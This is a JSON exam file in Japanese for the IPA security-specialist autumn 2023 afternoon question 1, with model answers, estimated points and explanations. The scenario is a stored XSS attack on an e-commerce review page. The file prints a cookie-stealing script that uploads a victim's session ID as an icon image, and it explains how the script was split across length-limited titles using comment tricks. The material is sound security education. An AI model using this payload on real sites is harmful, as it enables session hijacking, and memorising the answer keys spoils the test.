@@ -1,0 +1,556 @@
+{
+ "set": "r5a",
+ "no": 1,
+ "title": "WebアプリのXSS（レビュー機能）",
+ "source": "令和5年秋期 午後 問1",
+ "body": [
+  {
+   "type": "html",
+   "html": "<p class=\"lead\">問1　Webアプリケーションプログラムの開発に関する次の記述を読んで，設問に答えよ。</p><p>Q社は，洋服のEC事業を手掛ける従業員100名の会社である。WebアプリQというWebアプリケーションプログラムでECサイトを運営している。ECサイトのドメイン名は“□□□.co.jp”であり，利用者はWebアプリQにHTTPSでアクセスする。WebアプリQの開発と運用は，Q社開発部が行っている。今回，WebアプリQに，ECサイトの会員による商品レビュー機能を追加した。図1は，WebアプリQの主な機能である。</p><div class=\"fbox\"><div class=\"stp\">1.　会員登録機能<br>ECサイトの会員登録を行う。</div><div class=\"stp\">2.　ログイン機能<br>会員IDとパスワードで会員を認証する。ログインした会員には，セッションIDをcookieとして払い出す。</div><div class=\"stp\">3.　カートへの商品の追加及び削除機能<br>（省略）</div><div class=\"stp\">4.　商品の購入機能<br>ログイン済み会員だけが利用できる。（省略）</div><div class=\"stp\">5.　商品レビュー機能<br>商品レビューを投稿したり閲覧したりするページを提供する。商品レビューの投稿は，ログイン済み会員だけが利用できる。会員がレビューページに入力できる項目のうち，レビュータイトルとレビュー詳細の欄は自由記述が可能であり，それぞれ50字と300字の入力文字数制限を設けている。</div><div class=\"stp\">6.　会員プロフィール機能<br>アイコン画像をアップロードして設定するためのページ（以下，会員プロフィール設定ページという）や，クレジットカード情報を登録するページを提供する。どちらのページもログイン済み会員だけが利用できる。アイコン画像のアップロードは，次をパラメータとして，“https://□□□.co.jp/user/upload”に対して行う。<br>・画像ファイル<sup>1)</sup><br>・“https://□□□.co.jp/user/profile”にアクセスして払い出されたトークン<sup>2)</sup><br>パラメータのトークンが，“https://□□□.co.jp/user/profile”にアクセスして払い出されたものと一致したときは，アップロードが成功する。アップロードしたアイコン画像は，会員プロフィール設定ページや，レビューページに表示される。<br>（省略）</div></div><div class=\"note\">注<sup>1)</sup>　パラメータ名は，“uploadfile”である。<br>注<sup>2)</sup>　パラメータ名は，“token”である。</div><div class=\"cap\">図1　WebアプリQの主な機能</div><p>ある日，会員から，無地Tシャツのレビューページ（以下，ページVという）に16件表示されるはずのレビューが2件しか表示されていないという問合せが寄せられた。開発部のリーダーであるNさんがページVを閲覧してみると，画面遷移上おかしな点はなく，図2が表示された。</p><div class=\"fbox\">商品レビュー　無地Tシャツ<br><span style=\"border:1px solid var(--ink);border-radius:10px;padding:0 .6em\">レビューを投稿する</span><br>★ 4.9　16件のレビュー<br><br>◯ 会員A<br>　2023年4月10日<br>　★★★★★ Good<br>　Nice shirt!<br><br>◯ 会員B<br>　2023年4月1日<br>　★★★★　形も素材も良い<br>　サイズ感がぴったりフィットして気に入っています(&gt;_&lt;)<br>　手触りも良く，値段を考えると良い商品です。<br><br>以上，全16件のレビュー<br>（右側に無地Tシャツの画像）</div><div class=\"note\">注記　◯は，会員がアイコン画像をアップロードしていない場合に表示される画像である。</div><div class=\"cap\">図2　ページV</div><p>WebアプリQのレビューページでは，次の項目がレビューの件数分表示されるはずである。</p><div class=\"ind\">・レビューを投稿した会員のアイコン画像</div><div class=\"ind\">・レビューを投稿した会員の表示名</div><div class=\"ind\">・レビューが投稿された日付</div><div class=\"ind\">・レビュー評価（1～5個の★）</div><div class=\"ind\">・会員が入力したレビュータイトル</div><div class=\"ind\">・会員が入力したレビュー詳細</div><p>不審に思ったNさんはページVのHTMLを確認した。図3は，ページVのHTMLである。</p><pre class=\"fig\">（省略）\n&lt;div class=&quot;review-number&quot;&gt;16件のレビュー&lt;/div&gt;\n&lt;div class=&quot;review&quot;&gt;\n&lt;div class=&quot;icon&quot;&gt;&lt;img src=&quot;/users/dac6c8f12f867ed5/icon.png&quot;&gt;&lt;/div&gt;\n&lt;div class=&quot;displayname&quot;&gt;会員A&lt;/div&gt;\n&lt;div class=&quot;date&quot;&gt;2023年4月10日&lt;/div&gt;&lt;div class=&quot;star&quot;&gt;★★★★★&lt;/div&gt;\n&lt;div class=&quot;review-title&quot;&gt;Good&lt;script&gt;xhr=new XMLHttpRequest();/*&lt;/div&gt;\n&lt;div class=&quot;description&quot;&gt;a&lt;/div&gt;\n&lt;/div&gt;\n&lt;div class=&quot;review&quot;&gt;\n&lt;div class=&quot;icon&quot;&gt;&lt;img src=&quot;/users/dac6c8f12f867ed5/icon.png&quot;&gt;&lt;/div&gt;\n&lt;div class=&quot;displayname&quot;&gt;会員A&lt;/div&gt;\n&lt;div class=&quot;date&quot;&gt;2023年4月10日&lt;/div&gt;&lt;div class=&quot;star&quot;&gt;★★★★★&lt;/div&gt;\n&lt;div class=&quot;review-title&quot;&gt;*/url1=&quot;https://□□□.co.jp/user/profile&quot;;/*&lt;/div&gt;\n&lt;div class=&quot;description&quot;&gt;a&lt;/div&gt;\n&lt;/div&gt;\n（省略）\n&lt;div class=&quot;review&quot;&gt;\n&lt;div class=&quot;icon&quot;&gt;&lt;img src=&quot;/users/dac6c8f12f867ed5/icon.png&quot;&gt;&lt;/div&gt;\n&lt;div class=&quot;displayname&quot;&gt;会員A&lt;/div&gt;\n&lt;div class=&quot;date&quot;&gt;2023年4月10日&lt;/div&gt;&lt;div class=&quot;star&quot;&gt;★★★★★&lt;/div&gt;\n&lt;div class=&quot;review-title&quot;&gt;*/xhr2.send(form);}&lt;/script&gt;&lt;/div&gt;\n&lt;div class=&quot;description&quot;&gt;Nice shirt!&lt;/div&gt;\n&lt;/div&gt;\n&lt;div class=&quot;review&quot;&gt;\n&lt;div class=&quot;icon&quot;&gt;&lt;img src=&quot;/users/94774f6887f73b91/icon.png&quot;&gt;&lt;/div&gt;\n&lt;div class=&quot;displayname&quot;&gt;会員B&lt;/div&gt;\n&lt;div class=&quot;date&quot;&gt;2023年4月1日&lt;/div&gt;&lt;div class=&quot;star&quot;&gt;★★★★&lt;/div&gt;\n&lt;div class=&quot;review-title&quot;&gt;形も素材も良い&lt;/div&gt;\n&lt;div class=&quot;description&quot;&gt;サイズ感がぴったりフィットして気に入っています(&amp;amp;gt;_&amp;amp;lt;)&lt;br&gt;\n手触りも良く，値段を考えると良い商品です。&lt;/div&gt;\n&lt;/div&gt;\n&lt;div class=&quot;review-end&quot;&gt;以上，全16件のレビュー&lt;/div&gt;\n（省略）</pre><div class=\"cap\">図3　ページVのHTML</div><p>図3のHTMLを確認したNさんは，会員Aによって15件のレビューが投稿されていること，及びページVには長いスクリプトが埋め込まれていることに気付いた。Nさんは，ページVにアクセスしたときに生じる影響を調査するために，アクセスしたときにWebブラウザで実行されるスクリプトを抽出した。図4は，Nさんが抽出したスクリプトである。</p><pre class=\"fig\"> 1: xhr = new XMLHttpRequest();\n 2: url1 = &quot;https://□□□.co.jp/user/profile&quot;;\n 3: xhr.open(&quot;get&quot;, url1);\n 4: xhr.responseType = &quot;document&quot;; // レスポンスをテキストではなくDOMとして受信する。\n 5: xhr.send();\n 6: xhr.onload = function() {      // 以降は，1回目のXMLHttpRequest(XHR)のレスポンスの受信に成功してから実行される。\n 7:   page = xhr.response;\n 8:   token = page.getElementById(&quot;token&quot;).value;\n 9:   xhr2 = new XMLHttpRequest();\n10:   url2 = &quot;https://□□□.co.jp/user/upload&quot;;\n11:   xhr2.open(&quot;post&quot;, url2);\n12:   form = new FormData();\n13:   cookie = document.cookie;\n14:   fname = &quot;a.png&quot;;\n15:   ftype = &quot;image/png&quot;;\n16:   file = new File([cookie], fname, {type: ftype});\n      // アップロードするファイルオブジェクト\n      // 第1引数：ファイルコンテンツ\n      // 第2引数：ファイル名\n      // 第3引数：MIMEタイプなどのオプション\n17:   form.append(&quot;uploadfile&quot;, file);\n18:   form.append(&quot;token&quot;, token);\n19:   xhr2.send(form);\n20: }</pre><div class=\"note\">注記　スクリプトの整形とコメントの追記は，Nさんが実施したものである。</div><div class=\"cap\">図4　Nさんが抽出したスクリプト</div><p>Nさんは，会員Aの投稿はクロスサイトスクリプティング（XSS）<ruby>脆<rt>ぜい</rt></ruby>弱性を悪用した攻撃を成立させるためのものであるという疑いをもった。NさんがWebアプリQを調べたところ，WebアプリQには，会員が入力したスクリプトが実行されてしまう脆弱性があることを確認した。加えて，WebアプリQがcookieにHttpOnly属性を付与していないこと及びアップロードされた画像ファイルの形式をチェックしていないことも確認した。</p><p>Q社は，必要な対策を施し，会員への必要な対応も行った。</p>"
+  }
+ ],
+ "questions": [
+  {
+   "head": "設問1",
+   "level": 1,
+   "prompt": "この攻撃で使われたXSS脆弱性について答えよ。",
+   "inputs": []
+  },
+  {
+   "head": "(1)",
+   "level": 2,
+   "prompt": "XSS脆弱性の種類を解答群の中から選び，記号で答えよ。<div class='opts'><span>ア　DOM Based XSS</span><span>イ　格納型XSS</span><span>ウ　反射型XSS</span></div>",
+   "inputs": [
+    {
+     "key": "q1_1",
+     "label": "(1)",
+     "heading": "設問1(1)",
+     "type": "select",
+     "points": 5,
+     "options": [
+      "ア",
+      "イ",
+      "ウ"
+     ],
+     "accept": [
+      "イ"
+     ],
+     "model": "イ"
+    }
+   ]
+  },
+  {
+   "head": "(2)",
+   "level": 2,
+   "prompt": "WebアプリQにおける対策を，30字以内で答えよ。",
+   "inputs": [
+    {
+     "key": "q1_2",
+     "label": "(2)",
+     "heading": "設問1(2)",
+     "type": "long",
+     "points": 8,
+     "accept": [],
+     "model": "レビュータイトルを出力する前にエスケープ処理を施す。"
+    }
+   ]
+  },
+  {
+   "head": "設問2",
+   "level": 1,
+   "prompt": "図3について，入力文字数制限を超える長さのスクリプトが実行されるようにした方法を，50字以内で答えよ。",
+   "inputs": [
+    {
+     "key": "q2",
+     "label": "設問2",
+     "heading": "設問2",
+     "type": "long",
+     "points": 10,
+     "accept": [],
+     "model": "HTMLがコメントアウトされ一つのスクリプトになるような投稿を複数回に分けて行った。"
+    }
+   ]
+  },
+  {
+   "head": "設問3",
+   "level": 1,
+   "prompt": "図4のスクリプトについて答えよ。",
+   "inputs": []
+  },
+  {
+   "head": "(1)",
+   "level": 2,
+   "prompt": "図4の6～20行目の処理の内容を，60字以内で答えよ。",
+   "inputs": [
+    {
+     "key": "q3_1",
+     "label": "(1)",
+     "heading": "設問3(1)",
+     "type": "long",
+     "points": 10,
+     "accept": [],
+     "model": "XHRのレスポンスから取得したトークンとともに，アイコン画像としてセッションIDをアップロードする。"
+    }
+   ]
+  },
+  {
+   "head": "(2)",
+   "level": 2,
+   "prompt": "攻撃者は，図4のスクリプトによってアップロードされた情報をどのようにして取得できるか。取得する方法を，50字以内で答えよ。",
+   "inputs": [
+    {
+     "key": "q3_2",
+     "label": "(2)",
+     "heading": "設問3(2)",
+     "type": "long",
+     "points": 6,
+     "accept": [],
+     "model": "会員のアイコン画像をダウンロードして，そこからセッションIDの文字列を取り出す。"
+    }
+   ]
+  },
+  {
+   "head": "(3)",
+   "level": 2,
+   "prompt": "攻撃者が(2)で取得した情報を使うことによってできることを，40字以内で答えよ。",
+   "inputs": [
+    {
+     "key": "q3_3",
+     "label": "(3)",
+     "heading": "設問3(3)",
+     "type": "long",
+     "points": 5,
+     "accept": [],
+     "model": "ページVにアクセスした会員になりすまして，WebアプリQの機能を使う。"
+    }
+   ]
+  },
+  {
+   "head": "設問4",
+   "level": 1,
+   "prompt": "仮に，攻撃者が用意したドメインのサイトに図4と同じスクリプトを含むHTMLを準備し，そのサイトにWebアプリQのログイン済み会員がアクセスしたとしても，Webブラウザの仕組みによって攻撃は成功しない。この仕組みを，40字以内で答えよ。",
+   "inputs": [
+    {
+     "key": "q4",
+     "label": "設問4",
+     "heading": "設問4",
+     "type": "long",
+     "points": 6,
+     "accept": [],
+     "model": "スクリプトから別ドメインのURLに対してcookieが送られない仕組み"
+    }
+   ]
+  }
+ ],
+ "summary": [
+  {
+   "type": "text",
+   "tone": "note",
+   "text": "配点はIPA非公表のため推定（合計50点）"
+  },
+  {
+   "type": "notes",
+   "title": "出題趣旨（要約）",
+   "tone": "aim",
+   "items": [
+    "インシデント対応では、どの脆弱性がどう悪用されたかを理解して対策を検討する必要がある",
+    "本問はWebアプリの脆弱性が悪用されたインシデントが題材",
+    "HTMLやECMAScriptから脆弱性と問題点を読み解き、対策を立案する能力を問う"
+   ]
+  },
+  {
+   "type": "text",
+   "tone": "comment",
+   "text": "全体として正答率は平均的であった（講評）"
+  }
+ ],
+ "explanation": {
+  "intro": [
+   "出題趣旨：Webアプリの脆弱性が悪用されたインシデント対応を題材に、悪用されたXSSの把握と対応を問う（講評）",
+   "総評：全体の正答率は平均的（講評）",
+   "この問題の全体像：①どの型のXSSか・どこを直すか → ②文字数制限を分割投稿ですり抜けた方法 → ③スクリプトがセッションIDを画像として盗む流れ → ④ブラウザが別ドメインからの攻撃を防ぐ仕組み"
+  ],
+  "groups": [
+   {
+    "title": "設問1　XSSの種類と対策",
+    "entries": [
+     {
+      "key": "q1_1",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "スクリプトはレビューとして保存された",
+         "レビューを見た会員全員のブラウザで実行された"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "サーバに保存され、閲覧者全員に実行される＝格納型"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "イ（格納型XSS）"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "よくある誤答",
+        "tone": "wrong",
+        "items": [
+         "ア（DOM Based）：スクリプトがDOMを使うことと、脆弱性の型は別（講評の誤答）",
+         "ウ（反射型）：被害者ごとに罠のリンクを踏ませる型"
+        ]
+       },
+       {
+        "type": "glossary",
+        "title": "用語",
+        "tone": "terms",
+        "terms": [
+         {
+          "term": "DOM Based XSS",
+          "desc": "サーバを通らず、ブラウザ側のスクリプトの処理だけで起きるXSS"
+         }
+        ]
+       }
+      ]
+     },
+     {
+      "key": "q1_2",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "会員Bの詳細欄の記号は &amp;gt; とエスケープされていた",
+         "タイトル欄はエスケープされていない"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "出力する時にエスケープしていない欄を直す"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "“レビュータイトル”を",
+         "出力する前に“エスケープ”"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "よくある誤答",
+        "tone": "wrong",
+        "items": [
+         "“入力文字数を減らす”：設問2のとおり分割ですり抜けられる"
+        ]
+       },
+       {
+        "type": "glossary",
+        "title": "用語",
+        "tone": "terms",
+        "terms": [
+         {
+          "term": "エスケープ",
+          "desc": "&lt; を &amp;lt; のように置き換え、HTMLやスクリプトとして解釈させない処理"
+         }
+        ]
+       }
+      ]
+     }
+    ],
+    "after": [
+     {
+      "type": "notes",
+      "title": "講評（要約）",
+      "tone": "review",
+      "items": [
+       "(1)は正答率が平均的",
+       "多かった誤答：スクリプトがDOMを使っていたためか“DOM Based XSS”",
+       "IPAが求めていたこと：脆弱性の種類や状況に合った対策のため、特徴と対策まで正確に理解する"
+      ]
+     }
+    ]
+   },
+   {
+    "title": "設問2　文字数制限のすり抜け",
+    "entries": [
+     {
+      "key": "q2",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "タイトルは50字まで",
+         "図3：投稿の間に /* と */ が入っている",
+         "15件のレビューが並んで表示される"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "スクリプトを分けて何回も投稿",
+         "間にはさまるHTMLを /* … */ でコメントにして、一つのスクリプトにつなげる"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "“複数回に分けて”投稿",
+         "間のHTMLを“コメントアウト”",
+         "つなげて“一つのスクリプト”にする"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "よくある誤答",
+        "tone": "wrong",
+        "items": [
+         "“開発者ツールで入力制限を削除”（講評の誤答）：図3の痕跡と合わない"
+        ]
+       }
+      ]
+     }
+    ],
+    "after": [
+     {
+      "type": "notes",
+      "title": "講評（要約）",
+      "tone": "review",
+      "items": [
+       "正答率は平均的",
+       "多かった誤答：“開発者ツールで入力制限を削除して投稿した”＝確認不足",
+       "IPAの指摘：HTMLやスクリプトをよく見れば解けた",
+       "IPAが求めていたこと：攻撃者の痕跡を注意深く確かめ、攻撃方法を正確に把握する力"
+      ]
+     }
+    ]
+   },
+   {
+    "title": "設問3　スクリプトの動き",
+    "entries": [
+     {
+      "key": "q3_1",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "図4：XHRで/user/profileを取り、tokenを抜き出す",
+         "document.cookie（セッションID）をa.pngとしてアップロード"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "アイコン画像の変更機能を悪用して、セッションIDを“画像”として置く"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "XHRのレスポンスから“トークン”を取得",
+         "“セッションID”を“アイコン画像”としてアップロード"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "よくある誤答",
+        "tone": "wrong",
+        "items": [
+         "“攻撃者のサーバへ送る”：図4に外部への送信は無い"
+        ]
+       },
+       {
+        "type": "glossary",
+        "title": "用語",
+        "tone": "terms",
+        "terms": [
+         {
+          "term": "XHR",
+          "desc": "XMLHttpRequest。スクリプトからサーバへリクエストを送る仕組み"
+         }
+        ]
+       }
+      ]
+     },
+     {
+      "key": "q3_2",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "アイコン画像はレビューページに表示される＝誰でも取れる",
+         "画像の形式をチェックしていない"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "画像をダウンロードして、中の文字列を読む"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "会員の“アイコン画像”をダウンロード",
+         "そこから“セッションID”を取り出す"
+        ]
+       }
+      ]
+     },
+     {
+      "key": "q3_3",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "セッションIDがあれば、その会員としてアクセスできる"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "＝セッションハイジャック"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "ページVを見た“会員になりすまして”",
+         "WebアプリQの機能を使う"
+        ]
+       },
+       {
+        "type": "glossary",
+        "title": "用語",
+        "tone": "terms",
+        "terms": [
+         {
+          "term": "セッションハイジャック",
+          "desc": "他人のセッションIDを使って、その人に成り済ますこと"
+         }
+        ]
+       }
+      ]
+     }
+    ],
+    "after": [
+     {
+      "type": "notes",
+      "title": "講評（要約）",
+      "tone": "review",
+      "items": [
+       "(3)は正答率が高い",
+       "IPAの評価：ECサイトでcookieを取られる影響をよく理解できていた"
+      ]
+     }
+    ]
+   },
+   {
+    "title": "設問4　ブラウザの防御",
+    "entries": [
+     {
+      "key": "q4",
+      "blocks": [
+       {
+        "type": "notes",
+        "title": "根拠",
+        "tone": "reason",
+        "items": [
+         "別ドメインのサイトから同じスクリプトを動かす場合"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "考え方",
+        "tone": "think",
+        "items": [
+         "ブラウザは別のドメインへのリクエストにcookieを付けない（SameSite）",
+         "別オリジンのレスポンスも読めない（同一オリジンポリシー）"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "外せない要素",
+        "tone": "must",
+        "items": [
+         "スクリプトから“別ドメイン”のURLへ",
+         "“cookieが送られない”仕組み"
+        ]
+       },
+       {
+        "type": "notes",
+        "title": "よくある誤答",
+        "tone": "wrong",
+        "items": [
+         "“CSPで防ぐ”：WebアプリQは設定していない"
+        ]
+       },
+       {
+        "type": "glossary",
+        "title": "用語",
+        "tone": "terms",
+        "terms": [
+         {
+          "term": "同一オリジンポリシー",
+          "desc": "スクリプトが、別のオリジンのデータを読めないようにするブラウザの制限"
+         }
+        ]
+       }
+      ]
+     }
+    ],
+    "after": [
+     {
+      "type": "notes",
+      "title": "講評（要約）",
+      "tone": "review",
+      "items": [
+       "講評で個別の言及なし"
+      ]
+     }
+    ]
+   }
+  ]
+ }
+}
